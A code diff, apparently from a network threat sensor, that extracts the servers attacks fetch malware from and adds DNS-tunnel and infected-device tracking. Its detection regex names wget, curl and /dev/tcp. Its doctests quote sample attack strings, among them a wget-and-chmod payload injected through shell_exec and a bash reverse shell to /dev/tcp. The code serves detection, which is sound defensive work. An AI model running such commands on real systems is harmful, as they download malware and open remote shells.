@@ -79,24 +79,33 @@ _wake = threading.Event()
 # An attack that carries a command says where the malware is fetched from: "wget http:/5.6.7.8:43963/x.sh" (the log has one slash)
 _FETCHED_RE = re.compile(r"\b(?:wget|curl|fetch|tftp|ftpget|lwp-download)\s[^;|&]{0,200}?(?:(?:https?|t?ftp):/{1,2}|\s)([\w-]{1,63}(?:\.[\w-]{1,63}){1,8}(?::\d{1,5})?)(?=[/\s'\"|;&)]|\Z)|/dev/tcp/(\d{1,3}(?:\.\d{1,3}){3})/(\d{1,5})", re.I)
 _ATTACK_RE = re.compile(r"potential (?:remote code execution|directory traversal|web scanning|[\w ]+ injection)|config file access")
-_SENT_HEURISTICS = {"potential periodic beaconing": "beacon", "potential iot-malware download": "download", "direct .exe download": "download", "direct .dll download": "download", "direct .scr download": "download", "no such domain": "generated", "long domain": "generated"}
+_SENT_HEURISTICS = {"potential periodic beaconing": "beacon", "potential iot-malware download": "download", "direct .exe download": "download", "direct .dll download": "download", "direct .scr download": "download", "potential dga domains": "generated", "potential dns tunneling": "tunnel"}
+_INFECTED_RE = re.compile(r"potential (?:malware )?infection")
+_MORE_RE = re.compile(r" \(\+\d+ more\)\Z")
 _INTERNAL_RE = re.compile(r"\.(?:local|lan|corp|home|internal|intranet|private|localdomain|arpa|test|invalid|localhost)\Z")
 
 
 def fetched_from(trail):
-    """The servers an attack fetches its malware from
+    """{server: what is fetched from it} for the servers an attack gets its malware from
 
     >>> sorted(fetched_from("192.168.0.2(/index.php?x=shell_exec&y='wget%20http:/5.6.7.8:43963/x.sh%20-o%20/tmp/k;%20chmod') (HTTP 400)"))
     ['5.6.7.8:43963']
     >>> sorted(fetched_from("(/x?a=busybox+wget+-q+http:/net.evil.cc/a||bash -i >& /dev/tcp/5.6.7.9/4444)")), sorted(fetched_from("curl/8.1 (+http:/help.example)")), sorted(fetched_from("wget http://10.0.0.1/a"))
     (['5.6.7.9:4444', 'net.evil.cc'], [], [])
+    >>> fetched_from("(/x?a=wget%20http:/5.6.7.8/bins/x86?id=1%20-o%20a;curl%20http:/5.6.7.9:81/)")
+    {'5.6.7.8': '5.6.7.8/bins/x86', '5.6.7.9:81': ''}
     """
 
     text = trail.replace("+", " ")
     for _ in range(2):          # wget%2520http
         text = urllib.parse.unquote(text)
-    found = set(match.group(1) or "%s:%s" % match.group(2, 3) for match in _FETCHED_RE.finditer(text))
-    return set(_.lower() for _ in found if _is_outside(_))
+    retval = {}
+    for match in _FETCHED_RE.finditer(text):
+        server = (match.group(1) or "%s:%s" % match.group(2, 3)).lower()
+        if _is_outside(server) and not retval.get(server):
+            path = re.match(r"/[\w./~-]{1,100}(?=[?\s'\"|;&)]|\Z)", text[match.end():], re.A) if match.group(1) else None        # never what follows a "?"
+            retval[server] = server + path.group(0) if path else ""
+    return retval
 
 
 def _is_outside(host):
@@ -130,6 +139,7 @@ class Finds(object):
     def __init__(self):
         self.found = {}             # (how, what) -> entry
         self.infected = {}          # device -> malware it contacted
+        self.suspects = set()       # devices that the sensor says look infected
 
     def note(self, how, what, line, info="", trail="", device=None, source=None):
         if (how, what) not in self.found and len(self.found) >= MAX_FOLLOWED:
@@ -141,10 +151,10 @@ class Finds(object):
                 entry[name].add(value)
 
     def add(self, event, threat, line):
-        info, outside, listed = event["info"], verdict.from_outside(threat), "heuristic" not in event["reference"]
+        info, outside, listed = _MORE_RE.sub("", event["info"]), verdict.from_outside(threat), "heuristic" not in event["reference"]
         if outside:                 # the trail has the name of this network in it, so it is not sent
-            for server in fetched_from(event["trail"]):
-                self.note("server", server, line, source=threat.src)
+            for server, url in fetched_from(event["trail"]).items():
+                self.note("server", server, line, url, source=threat.src)
             if not listed and _ATTACK_RE.search(info) and _is_outside(threat.src):
                 self.note("attack", threat.src, line, info)
         elif listed:
@@ -153,11 +163,16 @@ class Finds(object):
                 self.note("name", name, line, info, threat.norm, threat.src)
             if info.endswith("(malware)") and len(self.infected) < MAX_DEVICES and not verdict._is_resolver(threat):
                 self.infected.setdefault(threat.src, set()).add(threat.norm)
+        elif _INFECTED_RE.search(info):     # its trail is the device itself, and that is not sent
+            if len(self.suspects) < MAX_DEVICES:
+                self.suspects.add(event["src_ip"])
         else:
             how = next((_SENT_HEURISTICS[_] for _ in _SENT_HEURISTICS if _ in info), None)
             if how:
                 note = re.search(r":\d+ \(([\w.-]+\.[a-z][\w-]+)\)", event["trail"])        # 1.2.3.4:443 (www.example.com)
                 what = note.group(1) if note else re.split(r"[ /(]", verdict.full_name(event["trail"]))[0]
+                if how == "tunnel":         # (what is smuggled out).zone, and only the zone may be told
+                    what = event["trail"].rpartition(").")[2]
                 if _is_outside(what) and "*" not in what:
                     self.note(how, what.lower(), line, info, device=threat.src)
 
@@ -165,7 +180,7 @@ class Finds(object):
         """The busiest of each kind"""
 
         retval, per_trail = [], collections.Counter()
-        for how, most in (("server", 100), ("name", 200), ("beacon", 50), ("download", 50), ("generated", 100), ("attack", 300)):
+        for how, most in (("server", 100), ("name", 200), ("beacon", 50), ("download", 50), ("tunnel", 50), ("generated", 100), ("attack", 300)):
             for (kind, what), entry in sorted((_ for _ in self.found.items() if _[0][0] == how), key=lambda _: (-len(_[1]["sources"]), -_[1]["events"], _[0])):
                 trail = entry["trail"]
                 if not most or trail and (trail not in public or per_trail[trail] >= MAX_NAMES):
@@ -174,7 +189,10 @@ class Finds(object):
                 per_trail[trail] += bool(trail)
                 # what else was on the devices that contacted it: next to known malware it is no coincidence
                 beside = sorted(set(_ for device in entry["devices"] for _ in self.infected.get(device, ()) if _ in public and _ != trail))[:3]
-                retval.append({"how": kind, "what": what, "trail": trail, "info": ", ".join(sorted(entry["infos"])[:3])[:120], "events": entry["events"], "devices": len(entry["devices"]), "sources": len(entry["sources"]), "beside": beside})
+                infos = sorted(entry["infos"])[:3]
+                while len(", ".join(infos)) > 120:      # whole ones: half an address is another one
+                    infos.pop()
+                retval.append({"how": kind, "what": what, "trail": trail, "info": ", ".join(infos), "infected": len(entry["devices"] & self.suspects), "events": entry["events"], "devices": len(entry["devices"]), "sources": len(entry["sources"]), "beside": beside})
         return retval
 
 
